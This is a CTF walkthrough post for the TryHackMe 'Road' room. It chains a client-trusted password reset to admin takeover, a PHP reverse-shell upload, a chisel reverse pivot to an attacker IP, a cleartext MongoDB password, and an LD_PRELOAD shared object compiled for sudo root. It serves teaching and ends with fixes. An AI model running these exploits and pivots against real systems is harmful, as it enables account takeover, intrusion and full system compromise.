@@ -1,0 +1,211 @@
+---
+title: 'Road'
+description: 'A hidden upload form and a broken password-reset let an unprivileged user take over the admin account; a PHP shell, an unauthenticated internal MongoDB, and a sudo LD_PRELOAD misconfig chain to root.'
+date: 2026-07-29
+platform: tryhackme
+room: 'Road'
+roomUrl: 'https://tryhackme.com/room/road'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'idor'
+  - 'php'
+  - 'rce'
+  - 'port-forwarding'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'insecure direct object reference'
+  - 'cleartext database credentials'
+  - 'insecure sudo configuration'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Road — Broken Password Reset to Admin, a PHP Shell, Mongo Loot, and LD_PRELOAD to Root**
+
+_A walkthrough of the "Road" boot2root on TryHackMe. A hidden upload form and a password-reset endpoint that trusts a client-controlled username let any registered user reset the admin's password and take over the account. From there, an unfiltered avatar upload gives a PHP web shell; an unauthenticated internal MongoDB leaks a reused password; and a sudo-allowed backup binary that keeps_ _`LD_PRELOAD`_ _gives root._
+
+> Flags, cracked/looted passwords, and the attacker IP are redacted. Road is an authorized training room on TryHackMe; everything here was performed against a legal practice target. Flag values are shown as `<redacted>`; the plaintext half of any credential is withheld.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+`gobuster` finds `/v2/` → register an account and log in → the profile page leaks `admin@sky.thm` and an avatar upload path `/v2/profileimages/` → the **ResetUser** feature trusts a **client-controlled** **`username`** (seen in Burp), so we reset **admin's** password and log in as admin → upload a **PHP reverse shell** as the admin avatar (no filter) → shell as `www-data`, grab **user.txt** → `linpeas` + `chisel` reveal an **internal, auth-less MongoDB** (27017) whose `backup` DB holds `webdeveloper:<redacted>` → `su webdeveloper` → `sudo -l` allows `/usr/bin/sky_backup_utility`, a `tar *` wrapper; `secure_path` blocks the wildcard trick, but `env_keep+=LD_PRELOAD` does not → **LD_PRELOAD** a malicious `.so` → **root**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu
+80/tcp open  http    Apache 2.4.41 (Ubuntu)
+```
+
+Directory brute-forcing the web root surfaces the interesting paths:
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt -t 120 -x php,txt,html
+# assets/      (301)
+# phpMyAdmin/  (301)
+# career.html  (200)
+# index.html   (200)
+# v2/          (301)   <- the real application
+```
+
+On `/career.html`, the "current openings" list looks truncated; the HTML has a block hidden with `display:none`. Flipping it to `display:block` reveals a hidden upload form — a hint that uploads matter here, though the real portal is under `/v2/`.
+
+### **Step 1 — Register, then take over admin via a broken password reset**
+
+`/v2/admin/login.html` offers a **Register** button, so we create a normal account and log in. Inside, most buttons are dead, but a few work:
+
+- **Profile** shows an avatar upload and a telling note: _"only admin has access to this feature. Please drop an email to_ _`admin@sky.thm`\*\*"_ — and leaks the avatar directory `/v2/profileimages/`.
+- **Users → ResetUser** lets us reset a password, but the **Username** field is greyed out (fixed to our own user).
+
+That grey-out is only client-side. Intercepting the reset `POST` in Burp shows the **username is sent in the request body** and fully editable:
+
+```text
+POST /v2/.../reset ...
+username=admin&password=NewPass123!     # change our own username -> admin
+```
+
+<Callout type="insight">
+
+The reset endpoint authorizes by **whatever username the client submits**, not by the logged-in session — a textbook **IDOR / broken access control**. A disabled form field is not a security control; the server must bind the reset to the authenticated user.
+
+</Callout>
+
+We set `username=admin`, submit, log out, and log back in as **admin** with our chosen password.
+
+### **Step 2 — Admin avatar upload → PHP web shell (user flag)**
+
+As admin, the profile avatar upload accepts a **PHP file** with no filtering. We upload a PHP reverse shell and trigger it from its known path:
+
+```text
+# upload revshell.php via Profile -> avatar, then:
+curl http://$IP/v2/profileimages/revshell.php
+```
+
+Catch the shell as `www-data` and read the user flag:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x -> uid=33(www-data)
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+cat /home/webdeveloper/user.txt
+# <redacted>
+```
+
+### **Step 3 — Internal MongoDB leaks a reused password**
+
+`linpeas` shows several services bound to loopback only:
+
+```text
+127.0.0.1:9000   127.0.0.1:27017   127.0.0.1:33060   127.0.0.1:3306
+```
+
+Port 27017 is MongoDB. We pivot in with `chisel` (reverse SOCKS) — or simply use the box's own `mongo` client — and find the database has **no access control**:
+
+```text
+# attacker:
+chisel server -p 8888 --reverse
+# target:
+./chisel client $ATTACKER_IP:8888 R:socks
+
+# on the box:
+mongo --port 27017
+> show dbs           # admin, backup, config, local
+> use backup
+> db.user.find()
+# ... { "Name" : "webdeveloper", "Pass" : "<redacted>" } ...
+```
+
+The `backup` database stores `webdeveloper`'s password in cleartext. It's reused for the local account:
+
+```text
+su webdeveloper     # password: <redacted>
+```
+
+### **Step 4 — Privilege escalation: sudo + LD_PRELOAD**
+
+`webdeveloper` can run one binary as root without a password:
+
+```text
+sudo -l
+# env_keep+=LD_PRELOAD
+# (ALL : ALL) NOPASSWD: /usr/bin/sky_backup_utility
+```
+
+`strings` shows the utility shells out to `tar` with a **wildcard**:
+
+```text
+tar -czvf /root/.backup/sky-backup.tar.gz /var/www/html/*
+```
+
+The classic `tar` wildcard trick (dropping `--checkpoint=1 --checkpoint-action=exec=...` files in `/var/www/html`) **fails here** because sudo's `secure_path` is set, so `tar` resolves from a trusted PATH. But the sudoers line keeps `LD_PRELOAD` — a far simpler win.
+
+<Callout type="insight">
+
+`env_keep+=LD_PRELOAD` means the environment variable survives into the root-run program. We preload a tiny shared object whose constructor drops a root shell — no need to understand what the binary does at all.
+
+</Callout>
+
+```text
+cat > /tmp/exploit.c <<'EOF'
+#include <stdlib.h>
+#include <unistd.h>
+void _init() { unsetenv("LD_PRELOAD"); setgid(0); setuid(0); system("/bin/bash"); }
+EOF
+gcc -fPIC -shared -nostartfiles -o /tmp/exploit.so /tmp/exploit.c
+
+sudo LD_PRELOAD=/tmp/exploit.so /usr/bin/sky_backup_utility
+# root@road:~# id -> uid=0(root)
+cat /root/root.txt
+# <redacted>
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — unauthenticated-to-root (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* A self-service account is enough to reach full root:
+
+- **Broken access control** in password reset = instant **admin account takeover** by any registered user.
+- **Unrestricted file upload** on the admin avatar = **remote code execution** as `www-data`.
+- An **unauthenticated internal MongoDB** stores a **reused cleartext password**, bridging the web user to a shell user.
+- A **sudo rule that keeps** **`LD_PRELOAD`** turns a single allowed binary into **arbitrary root code execution**.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Authorize server-side.** Bind password resets to the authenticated session; never trust a `username` submitted by the client, and never rely on a disabled form field.
+2. **Validate uploads.** Restrict avatar uploads to real image types, store them outside the web root (or with execution disabled), and randomize names.
+3. **Authenticate MongoDB.** Enable auth and bind it to loopback with real credentials; never store passwords in cleartext, and don't reuse them for OS accounts.
+4. **Tighten sudo.** Drop `env_keep+=LD_PRELOAD`, avoid wildcard `tar` in privileged scripts, and grant the narrowest possible command.
+
+</Callout>
+
+### **Takeaways**
+
+- **Disabled ≠ enforced.** A greyed-out field is UI, not authorization. The server has to re-check who may reset whom.
+- **Upload + known path = RCE.** Leaking `/v2/profileimages/` turned an unfiltered upload into a one-line shell.
+- **Internal services are still in scope.** `linpeas` + `chisel` surfaced an auth-less database that handed over a reused password.
+- **`LD_PRELOAD`** **in sudoers is a gift.** When the wildcard trick is blocked by `secure_path`, kept environment variables are the next thing to check.
+
+Thanks for reading. Road is a tidy chain where each weak link — client-trusted reset, unfiltered upload, open database, loose sudo — is independently fixable, yet together they walk an anonymous visitor all the way to root.
